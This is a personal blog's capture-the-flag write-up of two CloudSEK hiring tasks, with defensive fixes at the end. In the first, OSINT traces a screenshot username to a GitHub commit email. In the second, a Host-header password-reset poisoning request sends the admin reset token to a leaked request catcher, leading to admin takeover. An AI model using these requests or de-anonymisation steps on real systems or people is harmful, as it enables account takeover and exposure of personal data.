@@ -1,0 +1,287 @@
+<!doctype html>
+<html lang="en" class="no-js">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>A username, a Host header, an admin — Anlen Jeban</title>
+<meta name="description" content="Two CloudSEK CTF tasks: attribute a threat actor from one screenshot, then chain a debug leak and a poisoned password reset into admin access.">
+
+<link rel="canonical" href="https://an1en.github.io/writing/cloudsek-ctf-2026/">
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="Anlen Jeban">
+<meta property="og:title" content="A username, a Host header, an admin — Anlen Jeban">
+<meta property="og:description" content="Two CloudSEK CTF tasks: attribute a threat actor from one screenshot, then chain a debug leak and a poisoned password reset into admin access.">
+<meta property="og:url" content="https://an1en.github.io/writing/cloudsek-ctf-2026/">
+<meta property="og:image" content="https://an1en.github.io/og.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="A username, a Host header, an admin — Anlen Jeban">
+<meta name="twitter:description" content="Two CloudSEK CTF tasks: attribute a threat actor from one screenshot, then chain a debug leak and a poisoned password reset into admin access.">
+<meta name="twitter:image" content="https://an1en.github.io/og.png">
+<meta property="article:published_time" content="2026-08-31">
+<link rel="icon" href="../../favicon.svg" type="image/svg+xml">
+<link rel="icon" href="../../assets/img/favicon-32.png" sizes="32x32" type="image/png">
+<link rel="apple-touch-icon" href="../../assets/img/favicon-192.png">
+<link rel="preload" href="../../assets/fonts/source-serif-4-var-latin.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/inter-var-latin.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/site.css">
+<script>document.documentElement.className=document.documentElement.className.replace('no-js','js');setTimeout(function(){document.documentElement.classList.add('is-ready')},1400);</script>
+</head>
+<body>
+<a class="skip-link" href="#main">Skip to content</a>
+<header class="site-header" data-header>
+  <div class="wrap header-inner">
+    <a class="wordmark" href="../../">ANLEN JEBAN</a>
+    <nav class="nav" aria-label="Primary">
+      <a href="../../writing/" aria-current="page">Case files</a>
+      <a href="../../projects/">Projects</a>
+      <a href="../../about/">About</a>
+    </nav>
+    <a class="btn header-cta" href="mailto:anlenjeban7@gmail.com">Get in touch</a>
+    <details class="menu">
+      <summary class="menu__summary">Menu</summary>
+      <div class="menu__panel">
+        <nav aria-label="Mobile">
+          <a href="../../writing/">Case files</a>
+          <a href="../../projects/">Projects</a>
+          <a href="../../about/">About</a>
+          <a href="mailto:anlenjeban7@gmail.com">Get in touch</a>
+        </nav>
+      </div>
+    </details>
+  </div>
+</header>
+<main id="main">
+
+<header class="case-header wrap">
+  <div>
+    <p class="case-breadcrumb"><a href="../">Case files</a> / CloudSEK CTF 2026</p>
+    <h1 class="case-header__title">A username, a Host header, an admin</h1>
+    <p class="case-header__summary">One screenshot contained a username. A public commit contained an email. A debug file contained a request catcher, and a trusted Host header delivered the reset token. Two tasks, one lesson: small leaks chain.</p>
+    <dl class="case-meta">
+      <div><dt>Date</dt><dd>August 2026</dd></div>
+      <div><dt>Time</dt><dd>2h 45m</dd></div>
+      <div><dt>Platform</dt><dd>CloudSEK Hiring CTF</dd></div>
+      <div><dt>Result</dt><dd>8th globally · 300 points</dd></div>
+    </dl>
+  </div>
+  <figure class="case-header__media">
+    <img src="../../assets/img/writeups/writeup-9-12.webp" alt="Administrator panel reached after a password reset poisoning attack; the flag is redacted." width="1195" height="642" loading="eager" decoding="async">
+    <figcaption>The admin panel after a poisoned reset link. Flag redacted.</figcaption>
+  </figure>
+</header>
+
+<section class="attack wrap" data-attack aria-labelledby="attack-title">
+  <h2 id="attack-title">The path.</h2>
+  <p class="attack__lead">5 stages. Select one to see what it gave me and the command that produced it.</p>
+  <div class="attack__stages" role="tablist" aria-label="Attack stages">
+    <button class="attack__stage" type="button" role="tab" id="stage-1" aria-controls="panel-1" aria-selected="true" tabindex="0" data-stage>Username recon</button><button class="attack__stage" type="button" role="tab" id="stage-2" aria-controls="panel-2" aria-selected="false" tabindex="-1" data-stage>GitHub API</button><button class="attack__stage" type="button" role="tab" id="stage-3" aria-controls="panel-3" aria-selected="false" tabindex="-1" data-stage>Host header</button><button class="attack__stage" type="button" role="tab" id="stage-4" aria-controls="panel-4" aria-selected="false" tabindex="-1" data-stage>Token capture</button><button class="attack__stage" type="button" role="tab" id="stage-5" aria-controls="panel-5" aria-selected="false" tabindex="-1" data-stage>Admin access</button>
+  </div>
+  <div class="attack__panel" role="tabpanel" id="panel-1" aria-labelledby="stage-1" data-stage-panel><div><h3>The screenshot had one useful string</h3><p>The terminal screenshot showed a script path with a system username embedded in it. I pivoted that username through whatsmyname.app, found a Pinterest handle, and followed the handle to a GitHub profile.</p><p class="attack__gain">Gain: target identity</p></div><pre><code># the only lead in the screenshot
+/home/hackinggservices/desktop/customscript.py
+
+# pivot: username -&gt; social handle
+hackinggservices -&gt; joshuaclark02</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-2" aria-labelledby="stage-2" data-stage-panel hidden><div><h3>The commit metadata did the rest</h3><p>The target's Custom-Scripts repository had a commit from the day before. The GitHub commits API returns the author email in raw JSON. No exploit, no guessing: the address was in the response.</p><p class="attack__gain">Gain: personal email, first flag</p></div><pre><code>curl -s https://api.github.com/repos/joshuaclark02/Custom-Scripts/commits \
+  | jq -r &#x27;.[].commit.author.email&#x27;</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-3" aria-labelledby="stage-3" data-stage-panel hidden><div><h3>The reset link trusted the request</h3><p>The portal's debug JavaScript leaked a base64-encoded request-catcher URL. The forgot-password flow built its reset link from the incoming Host header. I sent a reset request with the request catcher in the Host header.</p><p class="attack__gain">Gain: attacker-controlled reset domain</p></div><pre><code>POST /forgot-password HTTP/1.1
+Host: 15.206.47.5:8080/attackerref</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-4" aria-labelledby="stage-4" data-stage-panel hidden><div><h3>The token arrived in public logs</h3><p>The application made the reset request itself, with the token in the URL path. The request catcher logged it. Within seconds I had the token and reference ID, without touching the victim's inbox.</p><p class="attack__gain">Gain: valid reset token</p></div><pre><code>GET /logs
+# reset token and reference ID appear in the request catcher</code></pre></div><div class="attack__panel" role="tabpanel" id="panel-5" aria-labelledby="stage-5" data-stage-panel hidden><div><h3>A new password and a dashboard</h3><p>I reconstructed the legitimate reset URL, set a new admin password, and logged in. The dashboard returned the second flag. The full chain was a username, a commit email, a debug file, and one trusted header.</p><p class="attack__gain">Gain: admin account takeover</p></div><pre><code>GET /reset-password?token=&lt;CAPTURED_TOKEN&gt;&amp;ref=&lt;REF_ID&gt;
+# set new password -&gt; login -&gt; /dashboard</code></pre></div>
+</section>
+
+<div class="case-layout wrap">
+  <aside class="case-aside"><nav class="toc" aria-label="On this page"><h2>Contents</h2><ul><li><a href="#task-1-inadvertent-exposure-osint">Task 1: Inadvertent Exposure (OSINT)</a></li><li><a href="#task-2-backdoor-broken-web">Task 2: Backdoor Broken (WEB)</a></li><li><a href="#summary">Summary</a></li><li><a href="#result">Result</a></li></ul></nav></aside>
+  <article>
+    <details class="toc-mobile"><summary>Contents</summary><nav class="toc" aria-label="On this page"><h2>Contents</h2><ul><li><a href="#task-1-inadvertent-exposure-osint">Task 1: Inadvertent Exposure (OSINT)</a></li><li><a href="#task-2-backdoor-broken-web">Task 2: Backdoor Broken (WEB)</a></li><li><a href="#summary">Summary</a></li><li><a href="#result">Result</a></li></ul></nav></details>
+    <div class="prose">
+      <h2 id="task-1-inadvertent-exposure-osint">Task 1: Inadvertent Exposure (OSINT)</h2>
+<h3 id="the-challenge">The Challenge</h3>
+<p>We were given a single screenshot of a Kali Linux terminal session showing an ongoing reconnaissance operation.</p>
+<figure><img src="../../assets/img/writeups/writeup-2-2.webp" alt="Kali Linux Terminal" width="1094" height="596" loading="lazy" decoding="async"><figcaption>The only artifact: a terminal screenshot with a script path and a username.</figcaption></figure>
+<p>The terminal revealed:</p>
+<ul>
+<li><strong>Tool:</strong> HackThis v1.2</li>
+<li><strong>Target:</strong> internal-service.local (192.168.1.10)</li>
+<li><strong>Script path:</strong> <code>/home/hackinggservices/desktop/customscript.py</code></li>
+<li><strong>Activity:</strong> Port scanning (8080/HTTP), vulnerability scanning, database service scan (35% complete)</li>
+</ul>
+<h3 id="the-approach">The Approach</h3>
+<p>The screenshot itself contained no extractable metadata, so I needed to find another way in. The key was the script path — specifically, the system username <code>hackinggservices</code> embedded within it.</p>
+<p>This username became my primary OSINT pivot point.</p>
+<h3 id="reconnaissance-chain">Reconnaissance Chain</h3>
+<p><strong>Step 1: Username Enumeration</strong></p>
+<p>I ran <code>hackinggservices</code> through whatsmyname.app, a username enumeration tool that checks presence across multiple platforms. The results returned several hits, with the most interesting being a Pinterest profile under the name <code>joshuaclark02</code>.</p>
+<p><strong>Step 2: GitHub Discovery</strong></p>
+<p>Using the new handle <code>joshuaclark02</code>, I searched GitHub and found a matching profile at <code>github.com/joshuaclark02</code>.</p>
+<p><strong>Step 3: Repository Analysis</strong></p>
+<p>Browsing through their public repositories, I found one called <code>Custom-Scripts</code>. A commit made just yesterday confirmed I was tracking the right target — the timing aligned with the CTF activity.</p>
+<p><strong>Step 4: API Enumeration</strong></p>
+<p>I accessed the GitHub API endpoint for the repository's commits:</p>
+<pre><code>https://api.github.com/repos/joshuaclark02/Custom-Scripts/commits
+</code></pre>
+<figure><img src="../../assets/img/writeups/writeup-3-3.webp" alt="GitHub API Response" width="807" height="448" loading="lazy" decoding="async"><figcaption>GitHub&#x27;s commit API returns the author email in raw JSON.</figcaption></figure>
+<p>Scanning through the raw JSON data, I found the target's email address exposed in the <code>commit.author.email</code> field.</p>
+<h3 id="the-flag">The Flag</h3>
+<pre><code>CloudSEK{[redacted]}
+</code></pre>
+
+<h2 id="task-2-backdoor-broken-web">Task 2: Backdoor Broken (WEB)</h2>
+<h3 id="the-challenge_1">The Challenge</h3>
+<p>We were presented with the StrikeVigil portal — a web application with several security misconfigurations that needed to be chained together for a full account takeover.</p>
+<figure><img src="../../assets/img/writeups/writeup-4-4.webp" alt="StrikeVigil Portal" width="706" height="865" loading="lazy" decoding="async"><figcaption>The StrikeVigil portal.</figcaption></figure>
+<h3 id="reconnaissance">Reconnaissance</h3>
+<p>During initial reconnaissance, I accessed the login page and examined the HTML source code. The developer had left comments in the source referencing internal JavaScript file paths, including a debug module.</p>
+<figure><img src="../../assets/img/writeups/writeup-5-5.webp" alt="HTML Source Code" width="1392" height="847" loading="lazy" decoding="async"><figcaption>Developer comments in the login page source point to debug JavaScript.</figcaption></figure>
+<p>Examining the referenced JavaScript files revealed two critical issues:</p>
+<p><strong>Finding 1: Hardcoded Credentials in app.js</strong></p>
+<figure><img src="../../assets/img/writeups/writeup-5-6.webp" alt="app.js Hardcoded Credentials" width="1173" height="136" loading="lazy" decoding="async"><figcaption>app.js ships a hardcoded admin email and a seeding TODO.</figcaption></figure>
+<p>The <code>app.js</code> file contained a hardcoded admin email address (<code>admin@strikevigil.com</code>) along with a TODO comment indicating the credential was seeded on first run.</p>
+<p><strong>Finding 2: Exposed Debug Endpoint in debug.js</strong></p>
+<figure><img src="../../assets/img/writeups/writeup-6-7.webp" alt="debug.js Base64 URL" width="763" height="235" loading="lazy" decoding="async"><figcaption>debug.js contains a base64-encoded request-catcher URL.</figcaption></figure>
+<p>The <code>debug.js</code> file contained a base64-encoded URL pointing to an internal request logging service running on port 8080.</p>
+<h3 id="exploitation">Exploitation</h3>
+<p><strong>Phase 1: Decoding the Debug URL</strong></p>
+<p>After decoding the base64 string from <code>debug.js</code>, the URL resolved to:</p>
+<figure><img src="../../assets/img/writeups/writeup-6-8.webp" alt="Base64 Decoding" width="724" height="757" loading="lazy" decoding="async"><figcaption>Decoding the debug URL points at an exposed request log.</figcaption></figure>
+<pre><code>http://15.206.47.5:8080/logs
+</code></pre>
+<p>This pointed to an internal request catcher service that was unintentionally exposed to the internet.</p>
+<p><strong>Phase 2: Password Reset Poisoning</strong></p>
+<p>I analyzed the forgot-password functionality and identified that the application was constructing the reset link using the <code>Host</code> header from the incoming request. This is a classic Host header injection vulnerability.</p>
+<figure><img src="../../assets/img/writeups/writeup-7-9.webp" alt="Password Reset Poisoning" width="1400" height="675" loading="lazy" decoding="async"><figcaption>The reset request with an attacker-controlled Host header.</figcaption></figure>
+<p>I sent a POST request to <code>/forgot-password</code> with a manipulated Host header:</p>
+<pre><code>POST /forgot-password HTTP/1.1
+Host: 15.206.47.5:8080/attackerref
+</code></pre>
+<p>The application accepted this and generated a reset link using the injected domain. The response headers confirmed this with <code>X-Debug-Reset-Domain</code> showing the attacker-controlled host.</p>
+<figure><img src="../../assets/img/writeups/writeup-7-10.webp" alt="Response Headers" width="1299" height="202" loading="lazy" decoding="async"><figcaption>The response confirms the injected reset domain.</figcaption></figure>
+<p><strong>Phase 3: Token Capture</strong></p>
+<p>The application itself made a request to the Request Catcher with the password reset token embedded in the URL path. Within seconds, the token appeared in the public logs at <code>/logs</code>.</p>
+<figure><img src="../../assets/img/writeups/writeup-8-11.webp" alt="Request Catcher Logs" width="824" height="545" loading="lazy" decoding="async"><figcaption>The reset token arrives in the public request log.</figcaption></figure>
+<p>I extracted the token value and reference ID from the logged request.</p>
+<p><strong>Phase 4: Password Reset</strong></p>
+<p>With the captured token and reference ID, I constructed the legitimate reset URL:</p>
+<pre><code>http://15.206.47.5:9090/reset-password?token=&lt;CAPTURED_TOKEN&gt;&amp;ref=&lt;REF_ID&gt;
+</code></pre>
+<p>Upon accessing this endpoint, the application validated the token and rendered a password reset form containing:</p>
+<figure><img src="../../assets/img/writeups/writeup-9-12.webp" alt="Password Reset Form" width="1195" height="642" loading="lazy" decoding="async"><figcaption>Admin panel after the reset. Flag redacted.</figcaption></figure>
+<ul>
+<li>A hidden token field</li>
+<li>A new password input field</li>
+<li>Title: "Set new password"</li>
+<li>Submit button: "Update password"</li>
+</ul>
+<p>I entered a new strong password and submitted the form. The application:
+1. Verified the token's validity and expiration status
+2. Updated the admin account's credentials in the backend database
+3. Issued a 302 redirect to <code>/login</code>
+4. Displayed a flash message: "Password updated. Please log in."
+5. Cleared the session cookie, invalidating any previous sessions</p>
+<p><strong>Phase 5: Admin Access</strong></p>
+<p>After submitting the login credentials, the application verified the email and password combination against its user database. Upon successful validation:
+- The server issued a new session cookie with administrative privileges
+- The browser was redirected to <code>/dashboard</code> via a 302 response</p>
+<p>The admin dashboard loaded successfully, and the CTF flag was displayed in a highlighted section.</p>
+<h3 id="the-flag_1">The Flag</h3>
+<pre><code>CloudSEK{[redacted]}
+</code></pre>
+
+<h2 id="summary">Summary</h2>
+<table>
+<thead>
+<tr>
+<th>Task</th>
+<th>Category</th>
+<th>Technique</th>
+<th>Difficulty</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>1</td>
+<td>OSINT</td>
+<td>Username enumeration → GitHub → API email leak</td>
+<td>Easy</td>
+</tr>
+<tr>
+<td>2</td>
+<td>Web</td>
+<td>Host header injection → Password reset poisoning → Account takeover</td>
+<td>Medium</td>
+</tr>
+</tbody>
+</table>
+<p>Both challenges demonstrated how seemingly minor oversights — a username in a script path, developer comments left in production code — can cascade into full compromise when chained together.</p>
+
+<h2 id="result">Result</h2>
+<figure><img src="../../assets/img/writeups/cloudsek-8th-place.webp" alt="8th Place — CloudSEK CTF 2026" width="1400" height="559" loading="lazy" decoding="async"><figcaption>8th globally, 300 points.</figcaption></figure>
+<table>
+<thead>
+<tr>
+<th>Detail</th>
+<th>Value</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Rank</td>
+<td><strong>8th Place</strong></td>
+</tr>
+<tr>
+<td>Points</td>
+<td>300</td>
+</tr>
+<tr>
+<td>Country</td>
+<td>India</td>
+</tr>
+</tbody>
+</table>
+    </div>
+
+    <section class="findings" aria-labelledby="findings-title">
+      <h2 id="findings-title">Findings and fixes.</h2>
+      <p class="findings__lead">What I would put in the client report: what broke, and what closes it.</p>
+      <div class="findings__grid">
+        <div><h3>What broke</h3><ul><li>Username reuse linked a system account to a public social profile.</li><li>GitHub commit metadata exposed a personal email address.</li><li>Developer comments and debug JavaScript shipped to production.</li><li>A debug request catcher was exposed to the internet.</li><li>The password reset link trusted the Host header.</li><li>The reset token was delivered to an attacker-controlled host and logged in plaintext.</li></ul></div>
+        <div><h3>What closes it</h3><ul><li>Use GitHub noreply addresses and scrub author emails from public commits.</li><li>Keep handles separate between personal and professional accounts.</li><li>Remove debug modules and source comments from production builds.</li><li>Never expose request catchers or debug endpoints publicly.</li><li>Build reset links from a fixed, configured origin and reject unknown Host headers.</li><li>Bind reset tokens to the account, expire them quickly, invalidate after one use, and never log the full token.</li></ul></div>
+      </div>
+      <div class="lesson">
+        <h3>What I’d do differently</h3>
+        <p>I found the username quickly, then spent too long looking for metadata in the screenshot. The artifact itself — paths, usernames, versions — was the lead. Next time I would build the username pivot checklist before touching the image.</p>
+      </div>
+      <p class="table-note">Flags and credentials are redacted. The full lab report is available on request. Originally published on <a href="https://medium.com/@anlenjeban7/cloud-sek-ctf-2026-56a8e24508eb" rel="noopener">Medium</a>.</p>
+    </section>
+
+    <a class="next-case" href="../hackthebox-oopsie/">
+      <div>
+        <p class="next-case__label">Next case file</p>
+        <p class="next-case__title">Four small bugs, one root shell</p>
+      </div>
+      <span class="next-case__arrow" aria-hidden="true">→</span>
+    </a>
+  </article>
+</div>
+
+</main>
+<footer class="site-footer">
+  <div class="wrap footer-grid">
+    <div>
+      <a class="footer-name" href="../../">Anlen Jeban</a>
+      <p>Active Directory red team specialist. Chennai, India.</p>
+    </div>
+    <nav class="footer-nav" aria-label="Footer">
+      <a href="../../writing/">Case files</a>
+      <a href="../../projects/">Projects</a>
+      <a href="../../about/">About</a>
+      <a href="../../feed.xml">RSS</a>
+      <a href="https://www.linkedin.com/in/an1en/">LinkedIn</a>
+      <a href="https://github.com/An1En">GitHub</a>
+      <a href="mailto:anlenjeban7@gmail.com">Email</a>
+    </nav>
+    <p class="footer-note">© 2026 Anlen Jeban. Built by hand. No trackers.</p>
+  </div>
+</footer>
+<script src="../../assets/js/site.js" defer></script>
+</body>
+</html>
